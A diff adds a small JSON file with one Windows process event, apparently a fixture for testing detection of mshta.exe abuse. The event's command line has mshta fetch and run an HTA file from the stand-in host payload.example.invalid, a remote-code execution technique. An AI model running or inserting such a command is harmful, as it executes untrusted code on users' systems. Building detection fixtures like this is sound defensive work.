@@ -1,0 +1,9 @@
+[
+  {
+    "Image": "C:\\Windows\\SysWOW64\\mshta.exe",
+    "CommandLine": "\"C:\\Windows\\SysWOW64\\mshta.exe\" https://payload.example.invalid/x.hta",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "User": "CONTOSO\\jdoe",
+    "Computer": "WS02.example.invalid"
+  }
+]
